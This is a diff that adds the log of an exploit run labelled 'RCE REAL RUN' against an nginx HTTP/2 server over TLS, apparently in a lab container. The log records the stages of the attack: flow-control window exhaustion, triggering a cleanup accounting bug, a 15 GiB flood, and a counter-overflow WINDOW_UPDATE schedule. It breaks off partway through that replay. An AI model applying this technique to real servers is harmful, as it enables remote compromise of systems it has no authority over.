@@ -1,0 +1,516 @@
+MARKER_ABSENT_OK
+=== RCE REAL RUN start 2026-11-21T12:26:26.9829380-03:00 | free RAM 23.1 GB ===
+15:26:27 INFO starting exploit: target=https://n2r-1318-tls profile=golden-nginx-1.31.8-debian13-amd64 candidate_profiles=1 command_bytes=25
+15:26:27 DEBUG TCP connected: endpoint=('172.26.0.2', 443) tuned=True MSS=1460 receive_window=262144
+15:26:27 INFO TLS connected: version=TLSv1.3 cipher=TLS_AES_256_GCM_SHA384 ALPN=h2
+15:26:27 INFO starting in-band HTTP/2 target profiling and window setup
+15:26:27 DEBUG server HTTP/2 SETTINGS: [[3, 128], [4, 65536], [5, 16777215], [9, 1]]
+15:26:27 DEBUG gate passed: runtime HTTP profile elapsed=0.251s frames=4 connection=open
+15:26:27 INFO runtime HTTP profile: resource=896 initial=2 probes + 71 full + 127 ranged bytes max_concurrent=128 candidates=golden-nginx-1.31.8-debian13-amd64
+15:26:28 DEBUG gate passed: initial-window exhaustion elapsed=0.255s frames=144 connection=open
+15:26:28 INFO initial HTTP/2 connection window exhausted
+15:26:28 DEBUG backpressure enabled: receive_window=1024 target_streams=(149, 151)
+15:26:28 INFO triggering cleanup accounting bug: bootstrap_bytes=7340032 TLS_KeyUpdates=262144
+15:26:28 DEBUG cleanup event: reserved=1792 targets=(149, 151) carrier_stream=153 release_stream=155
+15:26:36 INFO bootstrap upload needs bidirectional TCP progress; receiving buffered TLS records
+15:26:41 DEBUG bootstrap TLS upload complete: sent=14427776 buffered_ciphertext=2123425 elapsed=10.673s
+15:26:46 DEBUG gate passed: cleanup-overcredit oracle elapsed=4.988s frames=10 connection=open
+15:26:46 INFO vulnerable cleanup observed: target streams reset after public-byte release
+15:26:47 DEBUG gate passed: final-key synchronization elapsed=0.250s frames=1 connection=open
+15:26:47 INFO final TLS key synchronized; bulk window schedule can begin
+15:26:47 DEBUG streamer start: carrier first frame carrier_frames=1 first_stream=157 WINDOW_UPDATEs=0 sequence=1
+15:26:47 DEBUG streamer complete: carrier first frame elapsed=0.026s records=1025 application_bytes=16777224 wire_bytes=16799774 sequence=1026
+15:26:47 INFO sending fixed flood-budget carrier: 15.00 GiB plaintext
+15:26:47 DEBUG streamer start: carrier carrier_frames=960 first_stream=159 WINDOW_UPDATEs=0 sequence=1026
+15:26:50 INFO fixed carrier progress: 7% (1.00 GiB sent)
+15:26:50 DEBUG streamer progress: carrier phase=carrier done=64/960 records=65600 wire_bytes=1075185536 elapsed=2.18s
+15:26:52 INFO fixed carrier progress: 13% (2.00 GiB sent)
+15:26:52 DEBUG streamer progress: carrier phase=carrier done=128/960 records=131200 wire_bytes=2150371072 elapsed=4.34s
+15:26:54 INFO fixed carrier progress: 20% (3.00 GiB sent)
+15:26:54 DEBUG streamer progress: carrier phase=carrier done=192/960 records=196800 wire_bytes=3225556608 elapsed=6.58s
+15:26:56 INFO fixed carrier progress: 27% (4.00 GiB sent)
+15:26:56 DEBUG streamer progress: carrier phase=carrier done=256/960 records=262400 wire_bytes=4300742144 elapsed=8.63s
+15:26:58 INFO fixed carrier progress: 33% (5.00 GiB sent)
+15:26:58 DEBUG streamer progress: carrier phase=carrier done=320/960 records=328000 wire_bytes=5375927680 elapsed=10.81s
+15:27:00 INFO fixed carrier progress: 40% (6.00 GiB sent)
+15:27:00 DEBUG streamer progress: carrier phase=carrier done=384/960 records=393600 wire_bytes=6451113216 elapsed=12.91s
+15:27:03 INFO fixed carrier progress: 47% (7.00 GiB sent)
+15:27:03 DEBUG streamer progress: carrier phase=carrier done=448/960 records=459200 wire_bytes=7526298752 elapsed=15.07s
+15:27:05 INFO fixed carrier progress: 53% (8.00 GiB sent)
+15:27:05 DEBUG streamer progress: carrier phase=carrier done=512/960 records=524800 wire_bytes=8601484288 elapsed=17.18s
+15:27:07 INFO fixed carrier progress: 60% (9.00 GiB sent)
+15:27:07 DEBUG streamer progress: carrier phase=carrier done=576/960 records=590400 wire_bytes=9676669824 elapsed=19.26s
+15:27:09 INFO fixed carrier progress: 67% (10.00 GiB sent)
+15:27:09 DEBUG streamer progress: carrier phase=carrier done=640/960 records=656000 wire_bytes=10751855360 elapsed=21.34s
+15:27:11 INFO fixed carrier progress: 73% (11.00 GiB sent)
+15:27:11 DEBUG streamer progress: carrier phase=carrier done=704/960 records=721600 wire_bytes=11827040896 elapsed=23.43s
+15:27:13 INFO fixed carrier progress: 80% (12.00 GiB sent)
+15:27:13 DEBUG streamer progress: carrier phase=carrier done=768/960 records=787200 wire_bytes=12902226432 elapsed=25.56s
+15:27:15 INFO fixed carrier progress: 87% (13.00 GiB sent)
+15:27:15 DEBUG streamer progress: carrier phase=carrier done=832/960 records=852800 wire_bytes=13977411968 elapsed=27.61s
+15:27:17 INFO fixed carrier progress: 93% (14.00 GiB sent)
+15:27:17 DEBUG streamer progress: carrier phase=carrier done=896/960 records=918400 wire_bytes=15052597504 elapsed=29.72s
+15:27:19 INFO fixed carrier progress: 100% (15.00 GiB sent)
+15:27:19 DEBUG streamer progress: carrier phase=carrier done=960/960 records=984000 wire_bytes=16127783040 elapsed=31.87s
+15:27:19 DEBUG streamer progress: carrier phase=wu done=0/0 records=984000 wire_bytes=16127783040 elapsed=31.87s
+15:27:19 DEBUG streamer progress: carrier phase=done done=0/0 records=984000 wire_bytes=16127783040 elapsed=31.87s
+15:27:19 DEBUG streamer complete: carrier elapsed=31.869s records=984000 application_bytes=16106135040 wire_bytes=16127783040 sequence=985026
+15:27:20 DEBUG gate passed: carrier responses elapsed=0.255s frames=320 connection=open
+15:27:20 INFO fixed carrier complete: 15.00 GiB in 31.87s
+15:27:20 INFO replaying 8589934593 legal WINDOW_UPDATE frames across 96 owners
+15:27:20 DEBUG numeric schedule: start_window=0x1000006f4 target_distance=0x3838 tailored_update=0x7fffc0d5 tranches=[89478486, 89478486, 89478486, 89478486, 89478486, 89478486, 89478486, 89478486, 89478486, 89478486, 89478486, 89478486, 89478486, 89478486, 89478486, 89478486, 89478486, 89478486, 89478486, 89478486, 89478486, 89478486, 89478486, 89478486, 89478486, 89478486, 89478486, 89478486, 89478486, 89478486, 89478486, 89478486, 89478486, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485, 89478485]
+15:27:20 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.000s frames=2 connection=open
+15:27:20 DEBUG streamer start: WINDOW_UPDATE tranche 1 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478485 sequence=985027
+15:27:20 DEBUG streamer complete: WINDOW_UPDATE tranche 1 elapsed=0.863s records=70998 application_bytes=1163220305 wire_bytes=1164782261 sequence=1056025
+15:27:20 DEBUG numeric tranche 1/96 complete: updates=89478486 cumulative=89478486 owner_stream=799
+15:27:20 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.002s frames=1 connection=open
+15:27:20 DEBUG streamer start: WINDOW_UPDATE tranche 2 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478485 sequence=1056026
+15:27:21 DEBUG streamer complete: WINDOW_UPDATE tranche 2 elapsed=0.945s records=70998 application_bytes=1163220305 wire_bytes=1164782261 sequence=1127024
+15:27:21 DEBUG numeric tranche 2/96 complete: updates=89478486 cumulative=178956972 owner_stream=801
+15:27:21 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.004s frames=1 connection=open
+15:27:21 DEBUG streamer start: WINDOW_UPDATE tranche 3 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478485 sequence=1127025
+15:27:22 DEBUG streamer complete: WINDOW_UPDATE tranche 3 elapsed=0.934s records=70998 application_bytes=1163220305 wire_bytes=1164782261 sequence=1198023
+15:27:22 DEBUG numeric tranche 3/96 complete: updates=89478486 cumulative=268435458 owner_stream=803
+15:27:22 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.005s frames=1 connection=open
+15:27:22 DEBUG streamer start: WINDOW_UPDATE tranche 4 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478485 sequence=1198024
+15:27:23 DEBUG streamer complete: WINDOW_UPDATE tranche 4 elapsed=0.977s records=70998 application_bytes=1163220305 wire_bytes=1164782261 sequence=1269022
+15:27:23 DEBUG numeric tranche 4/96 complete: updates=89478486 cumulative=357913944 owner_stream=805
+15:27:23 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.003s frames=1 connection=open
+15:27:23 DEBUG streamer start: WINDOW_UPDATE tranche 5 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478485 sequence=1269023
+15:27:24 DEBUG streamer complete: WINDOW_UPDATE tranche 5 elapsed=0.776s records=70998 application_bytes=1163220305 wire_bytes=1164782261 sequence=1340021
+15:27:24 DEBUG numeric tranche 5/96 complete: updates=89478486 cumulative=447392430 owner_stream=807
+15:27:24 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.004s frames=1 connection=open
+15:27:24 DEBUG streamer start: WINDOW_UPDATE tranche 6 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478485 sequence=1340022
+15:27:25 DEBUG streamer complete: WINDOW_UPDATE tranche 6 elapsed=0.967s records=70998 application_bytes=1163220305 wire_bytes=1164782261 sequence=1411020
+15:27:25 DEBUG numeric tranche 6/96 complete: updates=89478486 cumulative=536870916 owner_stream=809
+15:27:25 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.000s frames=1 connection=open
+15:27:25 DEBUG streamer start: WINDOW_UPDATE tranche 7 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478485 sequence=1411021
+15:27:27 DEBUG streamer complete: WINDOW_UPDATE tranche 7 elapsed=1.604s records=70998 application_bytes=1163220305 wire_bytes=1164782261 sequence=1482019
+15:27:27 DEBUG numeric tranche 7/96 complete: updates=89478486 cumulative=626349402 owner_stream=811
+15:27:27 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.040s frames=1 connection=open
+15:27:27 DEBUG streamer start: WINDOW_UPDATE tranche 8 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478485 sequence=1482020
+15:27:28 DEBUG streamer complete: WINDOW_UPDATE tranche 8 elapsed=1.289s records=70998 application_bytes=1163220305 wire_bytes=1164782261 sequence=1553018
+15:27:28 DEBUG numeric tranche 8/96 complete: updates=89478486 cumulative=715827888 owner_stream=813
+15:27:28 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.000s frames=1 connection=open
+15:27:28 DEBUG streamer start: WINDOW_UPDATE tranche 9 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478485 sequence=1553019
+15:27:29 DEBUG streamer complete: WINDOW_UPDATE tranche 9 elapsed=0.730s records=70998 application_bytes=1163220305 wire_bytes=1164782261 sequence=1624017
+15:27:29 INFO WINDOW_UPDATE replay: 9% (9/96 tranches)
+15:27:29 DEBUG numeric tranche 9/96 complete: updates=89478486 cumulative=805306374 owner_stream=815
+15:27:29 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.004s frames=1 connection=open
+15:27:29 DEBUG streamer start: WINDOW_UPDATE tranche 10 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478485 sequence=1624018
+15:27:30 DEBUG streamer complete: WINDOW_UPDATE tranche 10 elapsed=1.180s records=70998 application_bytes=1163220305 wire_bytes=1164782261 sequence=1695016
+15:27:30 DEBUG numeric tranche 10/96 complete: updates=89478486 cumulative=894784860 owner_stream=817
+15:27:30 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.000s frames=1 connection=open
+15:27:30 DEBUG streamer start: WINDOW_UPDATE tranche 11 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478485 sequence=1695017
+15:27:31 DEBUG streamer complete: WINDOW_UPDATE tranche 11 elapsed=1.014s records=70998 application_bytes=1163220305 wire_bytes=1164782261 sequence=1766015
+15:27:31 DEBUG numeric tranche 11/96 complete: updates=89478486 cumulative=984263346 owner_stream=819
+15:27:31 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.000s frames=1 connection=open
+15:27:31 DEBUG streamer start: WINDOW_UPDATE tranche 12 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478485 sequence=1766016
+15:27:32 DEBUG streamer complete: WINDOW_UPDATE tranche 12 elapsed=1.381s records=70998 application_bytes=1163220305 wire_bytes=1164782261 sequence=1837014
+15:27:32 DEBUG numeric tranche 12/96 complete: updates=89478486 cumulative=1073741832 owner_stream=821
+15:27:32 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.043s frames=1 connection=open
+15:27:32 DEBUG streamer start: WINDOW_UPDATE tranche 13 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478485 sequence=1837015
+15:27:34 DEBUG streamer complete: WINDOW_UPDATE tranche 13 elapsed=1.489s records=70998 application_bytes=1163220305 wire_bytes=1164782261 sequence=1908013
+15:27:34 DEBUG numeric tranche 13/96 complete: updates=89478486 cumulative=1163220318 owner_stream=823
+15:27:34 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.043s frames=1 connection=open
+15:27:34 DEBUG streamer start: WINDOW_UPDATE tranche 14 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478485 sequence=1908014
+15:27:35 DEBUG streamer complete: WINDOW_UPDATE tranche 14 elapsed=1.398s records=70998 application_bytes=1163220305 wire_bytes=1164782261 sequence=1979012
+15:27:35 DEBUG numeric tranche 14/96 complete: updates=89478486 cumulative=1252698804 owner_stream=825
+15:27:35 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.042s frames=1 connection=open
+15:27:35 DEBUG streamer start: WINDOW_UPDATE tranche 15 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478485 sequence=1979013
+15:27:37 DEBUG streamer complete: WINDOW_UPDATE tranche 15 elapsed=1.267s records=70998 application_bytes=1163220305 wire_bytes=1164782261 sequence=2050011
+15:27:37 DEBUG numeric tranche 15/96 complete: updates=89478486 cumulative=1342177290 owner_stream=827
+15:27:37 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.000s frames=1 connection=open
+15:27:37 DEBUG streamer start: WINDOW_UPDATE tranche 16 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478485 sequence=2050012
+15:27:38 DEBUG streamer complete: WINDOW_UPDATE tranche 16 elapsed=0.875s records=70998 application_bytes=1163220305 wire_bytes=1164782261 sequence=2121010
+15:27:38 DEBUG numeric tranche 16/96 complete: updates=89478486 cumulative=1431655776 owner_stream=829
+15:27:38 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.006s frames=1 connection=open
+15:27:38 DEBUG streamer start: WINDOW_UPDATE tranche 17 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478485 sequence=2121011
+15:27:39 DEBUG streamer complete: WINDOW_UPDATE tranche 17 elapsed=0.994s records=70998 application_bytes=1163220305 wire_bytes=1164782261 sequence=2192009
+15:27:39 DEBUG numeric tranche 17/96 complete: updates=89478486 cumulative=1521134262 owner_stream=831
+15:27:39 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.000s frames=1 connection=open
+15:27:39 DEBUG streamer start: WINDOW_UPDATE tranche 18 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478485 sequence=2192010
+15:27:40 DEBUG streamer complete: WINDOW_UPDATE tranche 18 elapsed=1.317s records=70998 application_bytes=1163220305 wire_bytes=1164782261 sequence=2263008
+15:27:40 INFO WINDOW_UPDATE replay: 19% (18/96 tranches)
+15:27:40 DEBUG numeric tranche 18/96 complete: updates=89478486 cumulative=1610612748 owner_stream=833
+15:27:40 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.000s frames=1 connection=open
+15:27:40 DEBUG streamer start: WINDOW_UPDATE tranche 19 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478485 sequence=2263009
+15:27:41 DEBUG streamer complete: WINDOW_UPDATE tranche 19 elapsed=1.390s records=70998 application_bytes=1163220305 wire_bytes=1164782261 sequence=2334007
+15:27:41 DEBUG numeric tranche 19/96 complete: updates=89478486 cumulative=1700091234 owner_stream=835
+15:27:41 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.041s frames=1 connection=open
+15:27:41 DEBUG streamer start: WINDOW_UPDATE tranche 20 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478485 sequence=2334008
+15:27:43 DEBUG streamer complete: WINDOW_UPDATE tranche 20 elapsed=1.322s records=70998 application_bytes=1163220305 wire_bytes=1164782261 sequence=2405006
+15:27:43 DEBUG numeric tranche 20/96 complete: updates=89478486 cumulative=1789569720 owner_stream=837
+15:27:43 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.043s frames=1 connection=open
+15:27:43 DEBUG streamer start: WINDOW_UPDATE tranche 21 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478485 sequence=2405007
+15:27:44 DEBUG streamer complete: WINDOW_UPDATE tranche 21 elapsed=1.414s records=70998 application_bytes=1163220305 wire_bytes=1164782261 sequence=2476005
+15:27:44 DEBUG numeric tranche 21/96 complete: updates=89478486 cumulative=1879048206 owner_stream=839
+15:27:44 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.046s frames=1 connection=open
+15:27:44 DEBUG streamer start: WINDOW_UPDATE tranche 22 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478485 sequence=2476006
+15:27:46 DEBUG streamer complete: WINDOW_UPDATE tranche 22 elapsed=1.522s records=70998 application_bytes=1163220305 wire_bytes=1164782261 sequence=2547004
+15:27:46 DEBUG numeric tranche 22/96 complete: updates=89478486 cumulative=1968526692 owner_stream=841
+15:27:46 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.042s frames=1 connection=open
+15:27:46 DEBUG streamer start: WINDOW_UPDATE tranche 23 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478485 sequence=2547005
+15:27:47 DEBUG streamer complete: WINDOW_UPDATE tranche 23 elapsed=1.397s records=70998 application_bytes=1163220305 wire_bytes=1164782261 sequence=2618003
+15:27:47 DEBUG numeric tranche 23/96 complete: updates=89478486 cumulative=2058005178 owner_stream=843
+15:27:47 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.000s frames=1 connection=open
+15:27:47 DEBUG streamer start: WINDOW_UPDATE tranche 24 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478485 sequence=2618004
+15:27:48 DEBUG streamer complete: WINDOW_UPDATE tranche 24 elapsed=0.949s records=70998 application_bytes=1163220305 wire_bytes=1164782261 sequence=2689002
+15:27:48 DEBUG numeric tranche 24/96 complete: updates=89478486 cumulative=2147483664 owner_stream=845
+15:27:48 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.000s frames=1 connection=open
+15:27:48 DEBUG streamer start: WINDOW_UPDATE tranche 25 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478485 sequence=2689003
+15:27:49 DEBUG streamer complete: WINDOW_UPDATE tranche 25 elapsed=1.324s records=70998 application_bytes=1163220305 wire_bytes=1164782261 sequence=2760001
+15:27:49 DEBUG numeric tranche 25/96 complete: updates=89478486 cumulative=2236962150 owner_stream=847
+15:27:49 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.000s frames=1 connection=open
+15:27:49 DEBUG streamer start: WINDOW_UPDATE tranche 26 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478485 sequence=2760002
+15:27:51 DEBUG streamer complete: WINDOW_UPDATE tranche 26 elapsed=1.513s records=70998 application_bytes=1163220305 wire_bytes=1164782261 sequence=2831000
+15:27:51 DEBUG numeric tranche 26/96 complete: updates=89478486 cumulative=2326440636 owner_stream=849
+15:27:51 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.044s frames=1 connection=open
+15:27:51 DEBUG streamer start: WINDOW_UPDATE tranche 27 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478485 sequence=2831001
+15:27:52 DEBUG streamer complete: WINDOW_UPDATE tranche 27 elapsed=0.974s records=70998 application_bytes=1163220305 wire_bytes=1164782261 sequence=2901999
+15:27:52 INFO WINDOW_UPDATE replay: 28% (27/96 tranches)
+15:27:52 DEBUG numeric tranche 27/96 complete: updates=89478486 cumulative=2415919122 owner_stream=851
+15:27:52 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.006s frames=1 connection=open
+15:27:52 DEBUG streamer start: WINDOW_UPDATE tranche 28 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478485 sequence=2902000
+15:27:53 DEBUG streamer complete: WINDOW_UPDATE tranche 28 elapsed=1.203s records=70998 application_bytes=1163220305 wire_bytes=1164782261 sequence=2972998
+15:27:53 DEBUG numeric tranche 28/96 complete: updates=89478486 cumulative=2505397608 owner_stream=853
+15:27:53 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.000s frames=1 connection=open
+15:27:53 DEBUG streamer start: WINDOW_UPDATE tranche 29 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478485 sequence=2972999
+15:27:55 DEBUG streamer complete: WINDOW_UPDATE tranche 29 elapsed=1.365s records=70998 application_bytes=1163220305 wire_bytes=1164782261 sequence=3043997
+15:27:55 DEBUG numeric tranche 29/96 complete: updates=89478486 cumulative=2594876094 owner_stream=855
+15:27:55 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.000s frames=1 connection=open
+15:27:55 DEBUG streamer start: WINDOW_UPDATE tranche 30 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478485 sequence=3043998
+15:27:56 DEBUG streamer complete: WINDOW_UPDATE tranche 30 elapsed=1.420s records=70998 application_bytes=1163220305 wire_bytes=1164782261 sequence=3114996
+15:27:56 DEBUG numeric tranche 30/96 complete: updates=89478486 cumulative=2684354580 owner_stream=857
+15:27:56 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.040s frames=1 connection=open
+15:27:56 DEBUG streamer start: WINDOW_UPDATE tranche 31 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478485 sequence=3114997
+15:27:57 DEBUG streamer complete: WINDOW_UPDATE tranche 31 elapsed=1.409s records=70998 application_bytes=1163220305 wire_bytes=1164782261 sequence=3185995
+15:27:57 DEBUG numeric tranche 31/96 complete: updates=89478486 cumulative=2773833066 owner_stream=859
+15:27:57 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.043s frames=1 connection=open
+15:27:57 DEBUG streamer start: WINDOW_UPDATE tranche 32 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478485 sequence=3185996
+15:27:59 DEBUG streamer complete: WINDOW_UPDATE tranche 32 elapsed=1.359s records=70998 application_bytes=1163220305 wire_bytes=1164782261 sequence=3256994
+15:27:59 DEBUG numeric tranche 32/96 complete: updates=89478486 cumulative=2863311552 owner_stream=861
+15:27:59 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.042s frames=1 connection=open
+15:27:59 DEBUG streamer start: WINDOW_UPDATE tranche 33 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478485 sequence=3256995
+15:28:00 DEBUG streamer complete: WINDOW_UPDATE tranche 33 elapsed=1.268s records=70998 application_bytes=1163220305 wire_bytes=1164782261 sequence=3327993
+15:28:00 DEBUG numeric tranche 33/96 complete: updates=89478486 cumulative=2952790038 owner_stream=863
+15:28:00 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.040s frames=1 connection=open
+15:28:00 DEBUG streamer start: WINDOW_UPDATE tranche 34 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478484 sequence=3327994
+15:28:02 DEBUG streamer complete: WINDOW_UPDATE tranche 34 elapsed=1.330s records=70998 application_bytes=1163220292 wire_bytes=1164782248 sequence=3398992
+15:28:02 DEBUG numeric tranche 34/96 complete: updates=89478485 cumulative=3042268523 owner_stream=865
+15:28:02 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.000s frames=1 connection=open
+15:28:02 DEBUG streamer start: WINDOW_UPDATE tranche 35 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478484 sequence=3398993
+15:28:03 DEBUG streamer complete: WINDOW_UPDATE tranche 35 elapsed=1.420s records=70998 application_bytes=1163220292 wire_bytes=1164782248 sequence=3469991
+15:28:03 DEBUG numeric tranche 35/96 complete: updates=89478485 cumulative=3131747008 owner_stream=867
+15:28:03 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.042s frames=1 connection=open
+15:28:03 DEBUG streamer start: WINDOW_UPDATE tranche 36 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478484 sequence=3469992
+15:28:04 DEBUG streamer complete: WINDOW_UPDATE tranche 36 elapsed=1.388s records=70998 application_bytes=1163220292 wire_bytes=1164782248 sequence=3540990
+15:28:04 INFO WINDOW_UPDATE replay: 38% (36/96 tranches)
+15:28:04 DEBUG numeric tranche 36/96 complete: updates=89478485 cumulative=3221225493 owner_stream=869
+15:28:04 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.040s frames=1 connection=open
+15:28:04 DEBUG streamer start: WINDOW_UPDATE tranche 37 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478484 sequence=3540991
+15:28:06 DEBUG streamer complete: WINDOW_UPDATE tranche 37 elapsed=1.365s records=70998 application_bytes=1163220292 wire_bytes=1164782248 sequence=3611989
+15:28:06 DEBUG numeric tranche 37/96 complete: updates=89478485 cumulative=3310703978 owner_stream=871
+15:28:06 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.040s frames=1 connection=open
+15:28:06 DEBUG streamer start: WINDOW_UPDATE tranche 38 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478484 sequence=3611990
+15:28:07 DEBUG streamer complete: WINDOW_UPDATE tranche 38 elapsed=1.378s records=70998 application_bytes=1163220292 wire_bytes=1164782248 sequence=3682988
+15:28:07 DEBUG numeric tranche 38/96 complete: updates=89478485 cumulative=3400182463 owner_stream=873
+15:28:07 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.042s frames=1 connection=open
+15:28:07 DEBUG streamer start: WINDOW_UPDATE tranche 39 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478484 sequence=3682989
+15:28:09 DEBUG streamer complete: WINDOW_UPDATE tranche 39 elapsed=1.282s records=70998 application_bytes=1163220292 wire_bytes=1164782248 sequence=3753987
+15:28:09 DEBUG numeric tranche 39/96 complete: updates=89478485 cumulative=3489660948 owner_stream=875
+15:28:09 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.046s frames=1 connection=open
+15:28:09 DEBUG streamer start: WINDOW_UPDATE tranche 40 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478484 sequence=3753988
+15:28:10 DEBUG streamer complete: WINDOW_UPDATE tranche 40 elapsed=1.379s records=70998 application_bytes=1163220292 wire_bytes=1164782248 sequence=3824986
+15:28:10 DEBUG numeric tranche 40/96 complete: updates=89478485 cumulative=3579139433 owner_stream=877
+15:28:10 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.042s frames=1 connection=open
+15:28:10 DEBUG streamer start: WINDOW_UPDATE tranche 41 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478484 sequence=3824987
+15:28:12 DEBUG streamer complete: WINDOW_UPDATE tranche 41 elapsed=1.657s records=70998 application_bytes=1163220292 wire_bytes=1164782248 sequence=3895985
+15:28:12 DEBUG numeric tranche 41/96 complete: updates=89478485 cumulative=3668617918 owner_stream=879
+15:28:12 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.039s frames=1 connection=open
+15:28:12 DEBUG streamer start: WINDOW_UPDATE tranche 42 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478484 sequence=3895986
+15:28:13 DEBUG streamer complete: WINDOW_UPDATE tranche 42 elapsed=1.474s records=70998 application_bytes=1163220292 wire_bytes=1164782248 sequence=3966984
+15:28:13 DEBUG numeric tranche 42/96 complete: updates=89478485 cumulative=3758096403 owner_stream=881
+15:28:13 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.042s frames=1 connection=open
+15:28:13 DEBUG streamer start: WINDOW_UPDATE tranche 43 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478484 sequence=3966985
+15:28:15 DEBUG streamer complete: WINDOW_UPDATE tranche 43 elapsed=1.302s records=70998 application_bytes=1163220292 wire_bytes=1164782248 sequence=4037983
+15:28:15 DEBUG numeric tranche 43/96 complete: updates=89478485 cumulative=3847574888 owner_stream=883
+15:28:15 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.003s frames=1 connection=open
+15:28:15 DEBUG streamer start: WINDOW_UPDATE tranche 44 carrier_frames=0 first_stream=799 WINDOW_UPDATEs=89478484 sequence=4037984
+15:28:16 DEBUG streamer complete: WINDOW_UPDATE tranche 44 elapsed=1.091s records=70998 application_bytes=1163220292 wire_bytes=1164782248 sequence=4108982
+15:28:16 DEBUG numeric tranche 44/96 complete: updates=89478485 cumulative=3937053373 owner_stream=885
+15:28:16 DEBUG immediate gate passed: WINDOW_UPDATE owner elapsed=0.000s frames=1 connection=open
